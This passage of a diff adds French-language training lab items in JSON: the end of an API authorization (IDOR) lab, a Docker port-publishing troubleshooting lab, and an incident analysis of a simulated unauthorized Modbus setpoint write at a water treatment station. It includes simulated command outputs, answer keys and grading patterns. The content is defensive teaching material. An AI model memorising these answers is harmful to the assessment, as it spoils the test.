+           {"text": "Oui : sans jeton, elle répond 401", "correct": true, "why": "La requête sans Authorization est refusée."},
+           {"text": "Non", "why": "Le test sans jeton renvoie 401."}
+         ],
+         "explanation": "L'authentification est en place ; il faut maintenant tester l'autorisation."},
+        {"prompt": "Quelle vulnérabilité révèle la requête sur /orders/1043 ?", "format": "text", "accept": ["idor", "bola", "autorisation", "controle d.acces"],
+         "explanation": "Le client 42 lit la commande du client 77, avec adresse et téléphone : BOLA/IDOR (absence de contrôle d'autorisation au niveau de l'objet)."},
+        {"prompt": "Propose la correction côté serveur et le test automatisé associé.", "format": "rubric",
+         "rubric": [
+           {"label": "Filtrer par propriétaire (customer_id = utilisateur courant) dans la requête", "weight": 3, "any": ["customer_id", "proprietaire", "utilisateur courant", "current_user", "appartient"]},
+           {"label": "Répondre 404 (ou 403) pour un objet d'un autre client", "weight": 1, "any": ["404", "403"]},
+           {"label": "Test automatisé avec deux comptes", "weight": 2, "any": ["test", "deux comptes", "autre client", "pytest"]},
+           {"label": "Vérifier toutes les routes (GET, PUT, DELETE…)", "weight": 1, "any": ["toutes les routes", "delete", "put", "chaque route", "autres endpoints"]}
+         ],
+         "explanation": "Côté serveur : SELECT … WHERE id = :id AND customer_id = :current_customer → 404 si absent. Ajouter un test : le client A demande une commande du client B → 404. Appliquer le même contrôle à toutes les méthodes (GET, PUT, DELETE) et à toutes les routes recevant un identifiant."}
+      ]
+    },
+    {
+      "id": "lab-devops-docker",
+      "domain": "devops", "level": 3, "title": "Conteneuriser et déployer un service",
+      "summary": "Construis une image, lance le conteneur et diagnostique un problème de publication de port.",
+      "scenario": "Tu dois déployer l'API Python « notes » dans Docker sur un serveur de test. Le Dockerfile est prêt ; quelque chose ne fonctionne pas après le lancement.",
+      "prompt": "ops@srv-test:~/notes$",
+      "commands": [
+        {"match": "cat Dockerfile", "hint": "cat Dockerfile", "output": "FROM python:3.12-slim\nWORKDIR /app\nCOPY requirements.txt .\nRUN pip install --no-cache-dir -r requirements.txt\nCOPY . .\nRUN useradd -r app\nUSER app\nEXPOSE 8000\nCMD [\"gunicorn\", \"-b\", \"127.0.0.1:8000\", \"notes.wsgi\"]"},
+        {"match": "docker build .*", "hint": "docker build -t notes:1.0 .", "output": "[+] Building 21.4s (11/11) FINISHED\n => naming to docker.io/library/notes:1.0"},
+        {"match": "docker run .*notes.*", "hint": "docker run -d --name notes -p 8000:8000 notes:1.0", "output": "5c1e0f2b9a7d3e88c3c5a0e1b8f4d2c6a9e7b1f0d3c2a5e4b6f8a0c1d2e3f4a5"},
+        {"match": "docker ps", "hint": "docker ps", "output": "CONTAINER ID   IMAGE       COMMAND                  STATUS         PORTS                    NAMES\n5c1e0f2b9a7d   notes:1.0   \"gunicorn -b 127.0.0…\"   Up 2 minutes   0.0.0.0:8000->8000/tcp   notes"},
+        {"match": "curl .*(localhost|127\\.0\\.0\\.1):8000.*", "hint": "curl -v http://localhost:8000/health", "output": "*   Trying 127.0.0.1:8000...\n* Connected to localhost (127.0.0.1) port 8000\n> GET /health HTTP/1.1\n* Recv failure: Connexion ré-initialisée par le correspondant\ncurl: (56) Recv failure: Connexion ré-initialisée par le correspondant"},
+        {"match": "docker logs notes", "hint": "docker logs notes", "output": "[2026-03-10 10:02:11 +0000] [1] [INFO] Starting gunicorn 22.0.0\n[2026-03-10 10:02:11 +0000] [1] [INFO] Listening at: http://127.0.0.1:8000 (1)\n[2026-03-10 10:02:11 +0000] [7] [INFO] Booting worker with pid: 7"}
+      ],
+      "steps": [
+        {"prompt": "Le conteneur tourne et le port est publié, mais curl échoue. Quelle est la cause ?", "format": "single",
+         "choices": [
+           {"text": "gunicorn écoute sur 127.0.0.1 à l'intérieur du conteneur : le trafic arrivant par l'interface du conteneur n'est pas accepté", "correct": true, "why": "Dans un conteneur, 127.0.0.1 est la boucle locale du conteneur lui-même."},
+           {"text": "Le port n'est pas publié", "why": "docker ps montre 0.0.0.0:8000->8000/tcp."},
+           {"text": "L'utilisateur non root empêche d'écouter sur 8000", "why": "Seuls les ports < 1024 nécessitent des privilèges."},
+           {"text": "L'image n'a pas été construite", "why": "Le build a réussi et le conteneur tourne."}
+         ],
+         "explanation": "Docker redirige le port vers l'adresse du conteneur sur son réseau (eth0), pas vers sa boucle locale. Le service doit écouter sur 0.0.0.0 dans le conteneur."},
+        {"prompt": "Corrige la ligne CMD du Dockerfile.", "format": "text", "accept": ["0\\.0\\.0\\.0:8000"],
+         "explanation": "CMD [\"gunicorn\", \"-b\", \"0.0.0.0:8000\", \"notes.wsgi\"]"},
+        {"prompt": "Le service ne doit être accessible que depuis le serveur lui-même (un reverse proxy Nginx est devant). Comment publier le port ?", "format": "text", "accept": ["-p\\s*127\\.0\\.0\\.1:8000:8000"],
+         "explanation": "docker run -d --name notes -p 127.0.0.1:8000:8000 notes:1.1 : le port n'est publié que sur la boucle locale de l'hôte ; Nginx fait le lien avec l'extérieur. Rappel : les ports publiés sur 0.0.0.0 contournent UFW."}
+      ]
+    },
+    {
+      "id": "lab-ot-modbus",
+      "domain": "ot", "level": 4, "title": "Communications Modbus anormales",
+      "summary": "Analyse une capture du réseau de contrôle d'une station de déminéralisation (simulation).",
+      "scenario": "Station de déminéralisation : SCADA 10.10.2.10, poste d'ingénierie 10.10.2.20, automate de la chaîne 1 (PLC-1) 10.10.1.20. Une sonde passive a enregistré la nuit dernière. Registre 12 de PLC-1 = consigne de débit de soude (régénération).",
+      "prompt": "analyste@sonde-ot:~$",
+      "commands": [
+        {"match": "tshark .*-r capture\\.pcap.*", "hint": "tshark -r capture.pcap -Y modbus", "output": "  1 00:00:01 10.10.2.10 → 10.10.1.20 Modbus/TCP Query: Func 3 Read Holding Registers Ref 0 Count 20\n  2 00:00:01 10.10.1.20 → 10.10.2.10 Modbus/TCP Response: Func 3\n…\n812 02:47:13 10.10.2.20 → 10.10.1.20 Modbus/TCP Query: Func 43 Read Device Identification\n813 02:47:13 10.10.1.20 → 10.10.2.20 Modbus/TCP Response: Func 43 (VendorName, ProductCode, Revision)\n815 02:47:40 10.10.2.20 → 10.10.1.20 Modbus/TCP Query: Func 6 Write Single Register Ref 12 Value 480\n816 02:47:40 10.10.1.20 → 10.10.2.20 Modbus/TCP Response: Func 6 Ref 12 Value 480\n…\n901 03:05:02 10.10.2.10 → 10.10.1.20 Modbus/TCP Query: Func 3 Read Holding Registers Ref 0 Count 20"},
+        {"match": "cat reference_flux\\.txt", "hint": "cat reference_flux.txt", "output": "Référence des flux (validée par l'exploitation) :\n- 10.10.2.10 (SCADA) → PLC-1 : Func 3 (lecture) toutes les secondes ; Func 6 sur Ref 12 uniquement en journée, sur action opérateur tracée.\n- 10.10.2.20 (poste d'ingénierie) → PLC-1 : sessions de programmation lors des maintenances planifiées uniquement.\n- Consigne Ref 12 : plage normale 40 à 120 (L/h)."},
+        {"match": "cat planning_maintenance\\.txt", "hint": "cat planning_maintenance.txt", "output": "Maintenances planifiées : 14/03 08:00-12:00 (intégrateur, mise à jour IHM). Aucune intervention le 11/03."},
+        {"match": "cat journal_bastion\\.txt", "hint": "cat journal_bastion.txt", "output": "11/03 02:41:58 session ouverte : compte integrateur-x depuis 203.0.113.80 → poste-ingenierie (10.10.2.20) — aucune demande d'intervention associée\n11/03 02:52:31 session fermée"}
+      ],
+      "steps": [
+        {"prompt": "Quel événement de la capture est le plus préoccupant ?", "format": "single",
+         "choices": [
+           {"text": "L'écriture du registre 12 à la valeur 480 depuis le poste d'ingénierie à 02:47", "correct": true, "why": "Écriture hors plage (40-120), hors horaire, depuis une source non prévue pour cela."},
+           {"text": "Les lectures périodiques du SCADA", "why": "Elles correspondent à la référence."},
+           {"text": "La lecture d'identification Func 43", "why": "C'est de la reconnaissance, inquiétante, mais moins grave que l'écriture."}
+         ],
+         "explanation": "La consigne de soude passe à 480, quatre fois la limite haute de la plage normale, en pleine nuit, depuis le poste d'ingénierie hors maintenance : risque process majeur."},
+        {"prompt": "Combien de fois la valeur écrite dépasse-t-elle la limite haute de la plage normale (120) ?", "format": "numeric", "accept": [4],
+         "explanation": "480 / 120 = 4."},
+        {"prompt": "En croisant avec le journal du bastion, quelle hypothèse privilégies-tu ?", "format": "rubric",
+         "rubric": [
+           {"label": "Compte intégrateur utilisé sans intervention planifiée (compromis ou abus)", "weight": 3, "any": ["integrateur", "compte", "compromis", "vol", "abus", "non planifi", "sans demande"]},
+           {"label": "Rebond bastion → poste d'ingénierie → écriture automate", "weight": 2, "any": ["bastion", "rebond", "poste d'ingenierie", "02:4"]}
+         ],
+         "explanation": "Le compte integrateur-x s'est connecté via le bastion à 02:41 depuis 203.0.113.80 sans demande d'intervention, a rebondi sur le poste d'ingénierie et écrit la consigne à 02:47 : compromission probable des identifiants de l'intégrateur (ou action non autorisée)."},
+        {"prompt": "Quelles actions immédiates proposes-tu, sans perturber le fonctionnement de la station ?", "format": "rubric",
+         "rubric": [
+           {"label": "Alerter l'exploitation et vérifier/restaurer la consigne sur le terrain", "weight": 3, "any": ["exploitation", "consigne", "verifier", "restaurer", "terrain", "operateur"]},
+           {"label": "Vérifier la qualité de l'eau et l'état du process (analyses)", "weight": 2, "any": ["qualite", "analyse", "ph", "conductivite", "process"]},
+           {"label": "Désactiver le compte intégrateur et bloquer l'IP au bastion", "weight": 2, "any": ["desactiver", "bloquer", "compte", "203\\.0\\.113\\.80", "bastion"]},
+           {"label": "Préserver les preuves et vérifier l'intégrité du programme automate", "weight": 2, "any": ["preuve", "capture", "integrite", "programme", "journaux"]},
+           {"label": "Escalade : procédure d'incident, autorités (ARS, CERT/ANSSI)", "weight": 1, "any": ["ars", "anssi", "cert", "escalad", "incident", "autorite"]}
+         ],
+         "explanation": "Avec l'exploitation : vérifier immédiatement la consigne réelle et la restaurer (action opérateur tracée), contrôler la qualité de l'eau (pH, conductivité, analyses). Couper l'accès : désactiver integrateur-x, bloquer 203.0.113.80, exiger la ré-authentification des accès distants. Préserver captures et journaux, comparer le programme de PLC-1 à la référence. Déclencher la procédure d'incident, informer les autorités compétentes. Ensuite : bornes de consigne dans l'automate, alerte temps réel sur toute écriture hors plage, accès distants uniquement sur demande approuvée."}
+      ]
+    }
+  ]
+}
